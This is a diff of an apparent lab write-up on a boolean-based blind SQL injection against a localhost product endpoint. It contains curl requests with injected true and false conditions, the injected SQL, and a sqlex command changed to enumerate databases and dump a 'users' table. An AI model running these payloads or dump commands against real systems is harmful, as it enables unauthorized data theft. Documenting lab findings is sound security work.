@@ -14,7 +14,7 @@ The `id` GET parameter of `http://127.0.0.1:8000/mysql/product?id=1` is vulnerab
 1. Send the request with a **true** condition injected:
 
 ```bash
-curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2007822%3D7822'
+curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%2005258%3D5258'
 ```
 
 2. Send the identical request with a **false** condition — one bit of the injected expression flipped, everything else unchanged:
@@ -28,7 +28,7 @@ curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%201%3D2'
 4. The injected expression is:
 
 ```sql
- AND 07822=7822
+ AND 05258=5258
 ```
 
 5. Observed evidence: true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
@@ -36,7 +36,7 @@ curl -sS -k -i 'http://127.0.0.1:8000/mysql/product?id=1%20AND%201%3D2'
 ## Reproduction with sqlex
 
 ```bash
-sqlex -u 'http://127.0.0.1:8000/mysql/product?id=1' --dbms "MySQL" --technique B --banner --current-user --current-db -b
+sqlex -u 'http://127.0.0.1:8000/mysql/product?id=1' -t 'B' -b --flush-session --threads '8' --banner --current-user --current-db --hostname --dbs -D 'shop' --tables -T 'users' --columns --dump --output-json '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-findings.jsonl' --report '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/transcripts/LAB-01-report.md'
 ```
 
 ## Impact
